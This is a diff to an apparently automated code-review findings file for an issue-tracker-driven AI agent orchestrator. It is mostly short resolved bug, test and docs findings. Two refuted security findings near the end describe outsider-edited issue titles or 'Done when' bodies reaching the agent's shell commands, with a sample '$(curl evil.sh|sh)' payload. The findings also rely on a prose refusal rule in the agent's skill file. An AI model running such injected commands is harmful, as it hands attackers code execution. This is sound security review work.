+      "cited": [
+        {
+          "path": "client/src/lib/run-stats.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-12",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "server/src/agents/items-abort.service.ts",
+      "line": 5,
+      "claim": "The item-write gate rules live in a controller file, so a service in another module has to import from that controller",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/agents/items-abort.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-4",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "client/src/components/runs/RunsView.tsx",
+      "line": 632,
+      "claim": "RunsView still derives its scope and filter pipeline inside the component instead of in lib/",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/runs/RunsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-34",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "test/agents/agents-dispatch.test.ts",
+      "line": 149,
+      "claim": "Each suite still copies its own run-state fixture seeder, and test/helpers/store.ts still has no run-file helper",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "test/agents/agents-dispatch.test.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-36",
+      "severity": "Minor",
+      "dimensions": [
+        "architecture"
+      ],
+      "file": "server/src/agents/agents.controller.ts",
+      "line": 497,
+      "claim": "The routing layer still orders the side effects itself: the watchdog/config handler writes the config, then calls arm(), then calls tick()",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/agents.controller.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-5",
+      "severity": "Minor",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "client/src/lib/agents.ts",
+      "line": 523,
+      "claim": "MergeCheckResult and UncommittedItems are written out by hand on both sides of the boundary instead of living in shared/types.ts",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/lib/agents.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-37",
+      "severity": "Minor",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "client/src/components/settings/SettingsView.tsx",
+      "line": 29,
+      "claim": "The Amber CRT and Nightshift preview swatches paint a third colour that is not the accent those themes actually render",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/settings/SettingsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-38",
+      "severity": "Minor",
+      "dimensions": [
+        "fe-be"
+      ],
+      "file": "server/src/orchestrator/orchestrator.service.ts",
+      "line": 252,
+      "claim": "GET /api/orchestrator/archive reads each queue item's verification array without checking it exists; one run.json lacking it 500s the archive",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/orchestrator/orchestrator.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-14",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/items/sources/github.source.ts",
+      "line": 1257,
+      "claim": "The secondary-rate-limit branch of refusalFor (and its 429 answer through write-answer.util.ts) never runs on a write route",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/items/sources/github.source.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-15",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "scripts/sync-plugin.mjs",
+      "line": 203,
+      "claim": "pruneOldVersions runs a recursive rmSync over sibling plugin version directories, and no test covers it. Neither its keep-current-version guard nor its .in_use guard is tested",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "scripts/sync-plugin.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-16",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "skills/backlog/tools/backlog.test.mjs",
+      "line": 4545,
+      "claim": "The oracle for procStartOf's /proc/<pid>/stat field-22 parse is a copy of the code under test. A wrong field index would pass both liveness tests",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "skills/backlog/tools/backlog.test.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-17",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "skills/backlog/tools/backlog.test.mjs",
+      "line": 4622,
+      "claim": "The only test of the reused-pid branch (procStart mismatch means the holder is gone) is skipped wherever /proc is absent, so it never runs on the macOS dev machine",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "skills/backlog/tools/backlog.test.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-39",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/items/sources/github.source.ts",
+      "line": 300,
+      "claim": "state() posts the outcome comment before it closes the issue, and no test covers the comment failing",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/items/sources/github.source.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-7",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/items/sources/github.source.ts",
+      "line": 915,
+      "claim": "The comment write route has only a success-path test. The missing-issue branch (913) and the non-201 branch (915) never run",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/items/sources/github.source.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-40",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/agents/config.util.ts",
+      "line": 53,
+      "claim": "The empty-token branch of authHeaders is untested",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/config.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-41",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "server/src/agents/agents.service.ts",
+      "line": 2277,
+      "claim": "The 60-character cap in orchestrateSessionName is untested",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/agents.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-42",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "client/src/lib/run-authority.ts",
+      "line": 17,
+      "claim": "no test imports pickAuthority",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/lib/run-authority.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-43",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "client/src/hooks/usePersistedState.ts",
+      "line": 17,
+      "claim": "neither fail-open catch is tested (malformed JSON :17, throwing setItem :25)",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/hooks/usePersistedState.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-44",
+      "severity": "Minor",
+      "dimensions": [
+        "tests"
+      ],
+      "file": "client/src/hooks/useOrchestratorRuns.ts",
+      "line": 191,
+      "claim": "the failed-poll path (.catch keeps state) is untested",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/hooks/useOrchestratorRuns.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-18",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "README.md",
+      "line": 278,
+      "claim": "The Jira seam summary says \"read routes (seven), plus seven guarded POSTs: five config writes\"",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "README.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-19",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "README.md",
+      "line": 274,
+      "claim": "The board seam says \"four lazy sections behind a side rail\"",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "README.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-21",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/overview.md",
+      "line": 41,
+      "claim": "The data plane says \"Five artefacts hold everything\" and that the control file is the only flow from server to tool (line 51)",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/overview.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-22",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/overview.md",
+      "line": 92,
+      "claim": "The server module list and the skills paragraph are incomplete",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/overview.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-23",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/workflows/development.md",
+      "line": 75,
+      "claim": "Says the settings mount is the only place the server writes and lists watchdog config, pause/stop request and tracker-sync.json",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/workflows/development.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-24",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/workflows/publishing.md",
+      "line": 13,
+      "claim": "The publish steps say \"1. commit, on main\" then plain git push (line 17)",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/workflows/publishing.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-26",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/superpowers/specs/2026-09-19-tracker-phase3-write-back-verification.md",
+      "line": 6,
+      "claim": "Dead link: points to backlog/tasks/done/task-46-…md, and that file no longer exists",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/superpowers/specs/2026-09-19-tracker-phase3-write-back-verification.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-27",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docs/superpowers/specs/2026-09-21-tracker-phase4-live-verification.md",
+      "line": 5,
+      "claim": "Dead links: point to backlog/tasks/done/task-47-…md (line 5) and task-48-…md (line 7), and neither file exists",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "docs/superpowers/specs/2026-09-21-tracker-phase4-live-verification.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-45",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "docker-compose.yml",
+      "line": 167,
+      "claim": "Settings-mount comment says the server writes only watchdog.json, orchestrator-control/ and tracker-sync.json there",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "docker-compose.yml"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-13",
+      "severity": "Minor",
+      "dimensions": [
+        "docs"
+      ],
+      "file": "README.md",
+      "line": 340,
+      "claim": "Reference docs carry a stale docs-sync stamp, verified: 9cbf5e1",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "README.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-28",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/board/BoardView.tsx",
+      "line": 731,
+      "claim": "The item modal draws from open, a copy of the item taken when it was opened, and never re-reads it from the refetched items. After onReleased={refetch} (:747), or any poll or focus refetch, the modal keeps showing the old \"in progress\" row, groomed state and DispatchButton block (runBlockFor(open) at :738) until it is closed and reopened",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/components/board/BoardView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-29",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/lib/markdown.ts",
+      "line": 153,
+      "claim": "The renderer replaces all raw HTML with an empty string instead of escaping it, so item bodies silently lose text. Prose such as returns Promise<void> or Array<Item> outside backticks loses the generic, because marked parses <void>/<Item> as inline HTML tags",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "client/src/lib/markdown.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-30",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/agents/dashboards/dashboards.service.ts",
+      "line": 272,
+      "claim": "Every Settings › Dashboards save writes back the normalised file, not the file on disk. Any hand-written remote entry that fails validation is silently and permanently deleted by an unrelated save, such as moving the threshold slider. The same goes for a duplicate, a ninth entry, or an unknown key",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/agents/dashboards/dashboards.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-31",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/items/sources/github.source.ts",
+      "line": 262,
+      "claim": "Creating an out-of-scope item is two writes that are not atomic. If the close fails, the route reports failure but leaves an OPEN issue with no type: label, which the board then shows as an untyped open idea. A retry files a duplicate.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/items/sources/github.source.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-32",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/registry/registry.service.ts",
+      "line": 46,
+      "claim": "A registry.json that exists but fails to parse (truncated or hand-broken) silently shows as \"nothing registered yet\" with no error. This is the opposite of the refuse-when-unreadable stance that tick.json, jira.json and tracker-sync.json all take.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "server/src/registry/registry.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-33",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "skills/backlog-retro/tools/lib/sessions.mjs",
+      "line": 204,
+      "claim": "attachSessions gives every transcript of an item id to the latest run that dispatched it, even when the transcript sits in an older run's archived runs/<stem>/logs/. The older run's usage entries then show as unjoined with \"its cost is not in measured\", which is false, and the matched entries raise bogus usage-mismatch caveats",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-24",
+      "cited": [
+        {
+          "path": "skills/backlog-retro/tools/lib/sessions.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-27",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/runs/RunDetail.tsx",
+      "line": 697,
+      "claim": "The verify summary still prints the command and the ok/failed word with no separator, so it reads pnpm testok",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/runs/RunDetail.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-28",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/board/OrchestrateSheet.tsx",
+      "line": 172,
+      "claim": "mode is set once at mount while allowedModes (:164) is recomputed on every render, so if the ceiling drops while the sheet is open, Start still sends the old mode",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/board/OrchestrateSheet.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-46",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/settings/SettingsView.tsx",
+      "line": 499,
+      "claim": "The Dashboard link input keeps showing rejected text, or text with a trailing slash, when clampOrigin's result equals the value already stored",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/settings/SettingsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-47",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "client/src/components/settings/SettingsView.tsx",
+      "line": 262,
+      "claim": "Text size (and Archive after at :302) shows no selected option when the stored value is within LIMITS but is not one of the offered steps",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "client/src/components/settings/SettingsView.tsx"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-24",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/agents/items-abort.service.ts",
+      "line": 96,
+      "claim": "POST /api/items/abort returns a 500 TypeError instead of a 409 when the winning claim comment carries \"run\": null. Claim bodies come unvalidated from comments on public repos",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/items-abort.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-10",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/tracker/map-issue.ts",
+      "line": 189,
+      "claim": "The board's holder/started/phase come from the NEWEST unreleased claim, not the lowest live one, so a losing claim that survives (a failed deleteComment, or the after-read failure path) is shown as the holder.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/tracker/map-issue.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-6",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/items/sources/github.source.ts",
+      "line": 296,
+      "claim": "state() never checks whether the issue is already closed, unlike claim() at :363. A retry after a lost response posts a second outcome comment and can flip state_reason from completed to not_planned.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/items/sources/github.source.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-26",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "server/src/items/parse.util.ts",
+      "line": 70,
+      "claim": "sectionText finds the heading with a trimmed compare but ends the section with an untrimmed startsWith('## '), so an indented next heading never ends the section.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/items/parse.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-31",
+      "severity": "Minor",
+      "dimensions": [
+        "bugs"
+      ],
+      "file": "skills/backlog-orchestrate/tools/orchestrate.mjs",
+      "line": 5614,
+      "claim": "verify and watch still do lock-free read-modify-writes of the same run.json, so a watch tick that reads before verify's write and writes after it drops the verification rows",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/tools/orchestrate.mjs"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000001-nogit-23",
+      "severity": "Minor",
+      "dimensions": [
+        "security"
+      ],
+      "file": "skills/backlog-orchestrate/SKILL.md",
+      "line": 459,
+      "claim": "The run's <base> is still pasted unquoted into the driver's shell templates (pull --ff-only origin <base> :459, push origin <base> :1067).",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/SKILL.md"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-48",
+      "severity": "Minor",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/agents/items-abort.service.ts",
+      "line": 123,
+      "claim": "A forged claim can still make the board's release-claim button stop one of the operator's own sessions that is working a different item.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/agents/items-abort.service.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261015T000000-nogit-15",
+      "severity": "Minor",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/tracker/claim.ts",
+      "line": 117,
+      "claim": "parseClaim still trusts any comment that has the marker and a v1 JSON fence, without checking who wrote it. Any commenter can post a forged live claim and keep it alive, which blocks groom and execute on that issue.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/tracker/claim.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261024T000000-nogit-49",
+      "severity": "Minor",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/items/base-branch.util.ts",
+      "line": 66,
+      "claim": "The dashboard's base is still checked only with git check-ref-format --branch, a leading-- refusal and a show-ref existence check, and is then added verbatim to the orchestrate prompt and from there to SKILL.md's shell commands. Shell metacharacters that are legal in a ref name get through.",
+      "evidence": "",
+      "failureScenario": "",
+      "verification": "",
+      "status": "resolved",
+      "firstSeen": "2026-10-15",
+      "cited": [
+        {
+          "path": "server/src/items/base-branch.util.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-24",
+      "severity": "Important",
+      "dimensions": [
+        "security"
+      ],
+      "file": "server/src/tracker/map-issue.ts",
+      "line": 154,
+      "claim": "The #341 vetting pin covers only the issue body. The title is never pinned. An outside author can therefore change the title of an issue that has already been vetted, and the issue stays executable. That attacker-chosen title then reaches unattended shell commands.",
+      "evidence": "isUnvetted only compares pinned.record.pin !== bodyHash(issue.body), so editing the title leaves unvetted unset. trackerCandidates copies title: item.title into the run queue. skills/backlog-orchestrate/SKILL.md:1038 tells the headless driver to run git -C \"<base tree>\" merge --no-ff -m \"Merge backlog/<n>: <title>\" ..., and SKILL.md:1155 runs gh pr create ... --title \"<title>\". Both put the title inside double quotes, so a title such as $(curl evil.sh|sh) would expand if the driver pastes it in as written. Defusing it depends on the model rather than on code.",
+      "failureScenario": "",
+      "verification": "",
+      "status": "refuted",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "server/src/tracker/map-issue.ts"
+        }
+      ]
+    },
+    {
+      "id": "F-20261031T000000-nogit-25",
+      "severity": "Important",
+      "dimensions": [
+        "security"
+      ],
+      "file": "skills/backlog-orchestrate/tools/orchestrate.mjs",
+      "line": 2706,
+      "claim": "In code, a tracker run checks whether an outsider's issue is unvetted only once, when init builds the queue (unvettedGate, :2200). Pre-flight, which can be hours later in a long queue, reads the live issue body again and saves its ## Done when commands as approved without checking the pin again. verify then runs those commands with spawnSync(cmd, { shell: true }) (:6099). Scenario: an outsider files issue #N on a public repo, a trusted groom pins it, and init queues it. Before #N's turn, the outsider edits the body to add a fenced ## Done when command such as curl … \\",
+      "evidence": "sh. stage N preflight records that command, and verify's check at :6161 accepts it as \"carried at pre-flight\". The only thing left in the way is the execute session following the prose rule in skills/backlog-execute/SKILL.md:187 to refuse an unvetted item. | recordGateDoneWhen (:2706-2719) GETs /api/items/body and writes extractDoneWhenCommands into <id>.gate.json with no unvetted or pin check; it is called at :4026 if (enteringPreflight) recordGateDoneWhen(dir, run, itemId). In orchestrate.mjs, unvetted is read only by trackerCandidates/unvettedGate (:2200, :2253), never at pre-flight, dispatch or verify.",
+      "failureScenario": "",
+      "verification": "",
+      "status": "refuted",
+      "firstSeen": "2026-10-31",
+      "cited": [
+        {
+          "path": "skills/backlog-orchestrate/tools/orchestrate.mjs"
+        }
+      ]
+    }
+  ],
+  "cost": null
+}
